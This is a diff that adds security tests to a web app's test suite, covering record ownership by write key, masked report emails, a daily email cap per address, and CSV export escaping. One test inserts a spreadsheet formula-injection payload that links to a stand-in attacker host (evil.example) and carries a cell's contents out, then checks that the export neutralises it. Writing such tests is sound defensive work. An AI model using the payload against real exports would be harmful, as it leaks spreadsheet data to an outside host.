@@ -300,3 +300,70 @@ test('admin can save a sending account; the password is never returned', async (
   expect((await admin('mail-settings', { method: 'DELETE' })).status).toEqual(200);
   expect((await (await admin('mail-settings')).json()).hasPass).toEqual(false);
 });
+
+// ---------- security: record ownership, email caps, CSV formulas ----------
+
+const KEY = `${'k'.repeat(16)}0123456789abcdef`;
+const OTHER_KEY = 'x'.repeat(32);
+
+test('the first save with a write key claims the record; another key cannot overwrite it', async () => {
+  expect((await post({ ...RECORD, key: KEY })).status).toEqual(200);
+  const hijack = await post({ ...RECORD, key: OTHER_KEY, profile: { ...RECORD.profile, name: '冒名者', email: 'evil@example.com' } });
+  expect(hijack.status).toEqual(403);
+  expect((await post({ ...RECORD, profile: { ...RECORD.profile, name: '沒有金鑰' } })).status).toEqual(403);
+  expect((await post({ ...RECORD, key: KEY, step: 'result' })).status).toEqual(200);
+  const { record } = await (await admin(`records/${RECORD.id}`)).json();
+  expect(record.profile.name).toEqual('王小明');
+  expect(record.step).toEqual('result');
+});
+
+test('a record saved before write keys existed is claimed by the next save with a key', async () => {
+  expect((await post(RECORD)).status).toEqual(200);
+  expect((await post({ ...RECORD, key: KEY })).status).toEqual(200);
+  expect((await post({ ...RECORD, key: OTHER_KEY })).status).toEqual(403);
+});
+
+test('report email needs the write key and only answers with a masked address', async () => {
+  const sent = [];
+  setTestTransport(async (m) => { sent.push(m); });
+  await post({ ...RECORD, key: KEY });
+  // Someone who only knows the id (it is in every invite link) cannot send it or learn the address.
+  const stranger = await sendReport(RECORD.id);
+  expect(stranger.status).toEqual(403);
+  expect(JSON.stringify(await stranger.json())).not.toContain('ming@example.com');
+  expect(sent).toHaveLength(0);
+  const res = await fetch(`${base}/ikigai/report-email`, {
+    method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ id: RECORD.id, key: KEY }),
+  });
+  expect(res.status).toEqual(200);
+  expect((await res.json()).to).toEqual('mi***@example.com');
+  expect(sent).toHaveLength(1);
+});
+
+test('one address gets at most IKIGAI_MAIL_PER_ADDRESS reports a day, however many records point at it', async () => {
+  const sent = [];
+  setTestTransport(async (m) => { sent.push(m); });
+  const ids = ['spam00000000000001', 'spam00000000000002', 'spam00000000000003', 'spam00000000000004'];
+  const results = await ids.reduce(async (prev, id) => {
+    const done = await prev;
+    await post({ ...RECORD, id, profile: { ...RECORD.profile, email: 'Victim@Example.com' } });
+    return [...done, (await sendReport(id)).status];
+  }, Promise.resolve([]));
+  expect(results).toEqual([200, 200, 200, 429]);
+  expect(sent).toHaveLength(3);
+});
+
+test('the CSV export keeps formulas as text', async () => {
+  await post({ ...RECORD, profile: { ...RECORD.profile, name: '=HYPERLINK("https://evil.example/?"&E3,"open")' }, note: '+1+1' });
+  const csv = Buffer.from(await (await admin('export.csv')).arrayBuffer()).toString('utf8');
+  expect(csv).toContain('"\'=HYPERLINK(');
+  expect(csv).not.toMatch(/(^|,)"=HYPERLINK/m);
+  expect(csv).toContain('"\'+1+1"');
+});
+
+test('a malformed city header does not break saving', async () => {
+  const res = await fetch(`${base}/ikigai/records`, {
+    method: 'POST', headers: { 'Content-Type': 'application/json', 'x-vercel-ip-city': '%E0%A4%A' }, body: JSON.stringify(RECORD),
+  });
+  expect(res.status).toEqual(200);
+});
